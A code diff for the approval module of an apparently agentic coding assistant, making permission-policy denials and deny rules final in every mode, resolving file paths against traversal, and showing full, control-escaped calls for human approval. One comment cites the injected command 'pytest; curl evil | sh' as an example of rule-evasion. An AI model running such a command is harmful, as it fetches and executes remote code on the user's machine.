@@ -1,24 +1,26 @@
 # Decides whether each tool call may run, and appends every decision to a
 # JSONL log so a run can be checked afterwards.
 #
-# Modes:
+# The permission policy (policy.py) goes first in every mode, and its
+# denials are final. Deny rules also apply in every mode. After that:
 #   ask    - the human answers y/n for every call
 #   rules  - the first matching rule in config.yaml decides; "ask" rules and
 #            calls no rule matches go to the human
-#   auto   - everything is allowed (only for throwaway workspaces)
+#   auto   - everything else is allowed (only for throwaway workspaces, it
+#            isn't a sandbox)
 # When running unattended there is no human, so anything that would be asked
 # is denied instead.
 
 import json
-from dataclasses import dataclass
 from datetime import datetime, timezone
 from fnmatch import fnmatchcase
 from pathlib import Path
 from typing import Callable
 
-from assistant.agent.tools import short_args
+from assistant.agent.policy import Decision, Policy
 from assistant.client import ToolCall
 from assistant.config import ApprovalConfig
+from assistant.safe_text import escape_control
 
 # Commands run without a shell, so these characters do nothing special. A rule
 # like `pytest*` could still be fooled into allowing `pytest; curl evil | sh`
@@ -27,18 +29,11 @@ from assistant.config import ApprovalConfig
 SHELL_CHARS = set(";&|`$()<>\n")
 
 
-@dataclass
-class Decision:
-    action: str  # "allow" or "deny"
-    reason: str
-    rule: str | None = None  # the rule that matched, written out as text
-    by: str = "rule"  # who decided: rule, human, auto or unattended
-
-
 class Approver:
     def __init__(
         self,
         config: ApprovalConfig,
+        policy: Policy,
         unattended: bool = False,
         input_fn: Callable[[str], str] = input,
         print_fn: Callable[[str], None] = print,
@@ -46,12 +41,13 @@ class Approver:
         self.mode = config.mode
         self.rules = config.rules
         self.log_path = Path(config.log_path)
+        self.policy = policy
         self.unattended = unattended
         self.input_fn = input_fn
         self.print_fn = print_fn
 
     def decide(self, call: ToolCall) -> Decision:
-        decision = self._decide(call)
+        decision = self.policy.check(call) or self._decide(call)
         self._log(call, decision)
         return decision
 
@@ -68,33 +64,44 @@ class Approver:
         ]
 
     def _decide(self, call: ToolCall) -> Decision:
+        rule = find_rule(self.rules, call.name, self._target(call))
+        text = rule_text(rule) if rule else None
+        # A deny rule counts in every mode, not just rules mode
+        if rule and rule["action"] == "deny":
+            return Decision("deny", f"blocked by rule {text}", text)
         if self.mode == "auto":
             return Decision("allow", "auto mode allows every call", by="auto")
         if self.mode == "ask":
             return self._ask_human(call, "ask mode", None)
 
-        rule = find_rule(self.rules, call)
         if rule is None:
             return self._ask_human(call, "no rule matched", None)
-        text = rule_text(rule)
-        if rule["action"] == "deny":
-            return Decision("deny", f"blocked by rule {text}", text)
         if rule["action"] == "ask":
             return self._ask_human(call, f"rule {text}", text)
         if has_shell_chars(call):
             return self._ask_human(call, "the command has shell characters", text)
         return Decision("allow", f"allowed by rule {text}", text)
 
+    def _target(self, call: ToolCall) -> str:
+        # What a rule's `match` glob is checked against: the command for
+        # run_command, and for the file tools the path the tool will really
+        # touch, so `src/../secrets/key` can't dodge a `secrets/*` rule.
+        if not isinstance(call.arguments, dict):
+            return ""
+        if call.name == "run_command":
+            return str(call.arguments.get("command", ""))
+        path = str(call.arguments.get("path", ""))
+        return self.policy.relative_path(path) or path
+
     def _ask_human(self, call: ToolCall, why: str, rule: str | None) -> Decision:
         if self.unattended:
             reason = f"{why}, and nobody is here to approve it (unattended run)"
             return Decision("deny", reason, rule, by="unattended")
 
-        # Show the whole file for writes, since that's what is being approved
-        if call.name == "write_file" and isinstance(call.arguments, dict):
-            self.print_fn(str(call.arguments.get("content", "")))
+        # Show everything that's being approved, not a shortened version
+        self.print_fn(describe_call(call))
         try:
-            answer = self.input_fn(f"Allow {call.name} {short_args(call)}? [y/n] ")
+            answer = self.input_fn(f"Allow this {call.name}? [y/n] ")
         except (EOFError, KeyboardInterrupt):
             answer = ""
         if answer.strip().lower() in ("y", "yes"):
@@ -116,20 +123,26 @@ class Approver:
             log.write(json.dumps(entry) + "\n")
 
 
-def match_target(call: ToolCall) -> str:
-    # What a rule's `match` glob is checked against: the command for
-    # run_command and the path for the file tools.
+def describe_call(call: ToolCall) -> str:
+    # The full call for the approval prompt, with control characters escaped
+    # so terminal tricks can't hide part of a command or file.
     if not isinstance(call.arguments, dict):
-        return ""
-    key = "command" if call.name == "run_command" else "path"
-    return str(call.arguments.get(key, ""))
+        return escape_control(f"{call.name} {call.arguments}")
+    args = call.arguments
+    if call.name == "write_file":
+        content = str(args.get("content", ""))
+        text = f"write_file {args.get('path')}\n--- content ---\n{content}\n--- end of content ---"
+    elif call.name == "run_command":
+        text = f"run_command: {args.get('command')}"
+    else:
+        text = f"{call.name} {args.get('path', args)}"
+    return escape_control(text)
 
 
-def find_rule(rules: list[dict], call: ToolCall) -> dict | None:
+def find_rule(rules: list[dict], tool: str, target: str) -> dict | None:
     # First match wins, so put deny rules above broad allow rules
-    target = match_target(call)
     for rule in rules:
-        if rule["tool"] == call.name and fnmatchcase(target, rule.get("match", "*")):
+        if rule["tool"] == tool and fnmatchcase(target, rule.get("match", "*")):
             return rule
     return None
 
@@ -139,4 +152,6 @@ def rule_text(rule: dict) -> str:
 
 
 def has_shell_chars(call: ToolCall) -> bool:
-    return call.name == "run_command" and bool(SHELL_CHARS & set(match_target(call)))
+    if call.name != "run_command" or not isinstance(call.arguments, dict):
+        return False
+    return bool(SHELL_CHARS & set(str(call.arguments.get("command", ""))))
